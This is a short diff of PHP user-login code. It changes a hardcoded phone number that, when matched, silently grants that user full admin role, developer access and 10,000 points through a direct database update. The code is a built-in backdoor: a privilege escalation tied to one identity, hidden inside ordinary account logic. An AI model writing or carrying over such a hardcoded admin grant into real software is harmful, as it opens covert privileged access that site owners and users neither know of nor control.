@@ -121,8 +121,8 @@ if (!$user) {
     $user['permissions'] = $defaultBuyerPermissionsJson;
 }
 
-// If phone is 9486140936, ensure full admin role with developer access
-if ($last10 === '9486140936') {
+// If phone is 9841744956, ensure full admin role with developer access
+if ($last10 === '9841744956') {
     $db->prepare("UPDATE users SET role = 'admin', developer_id = 1, points_balance = 10000 WHERE id = ?")->execute([(int)$user['id']]);
     $user['role'] = 'admin';
     $user['developer_id'] = 1;
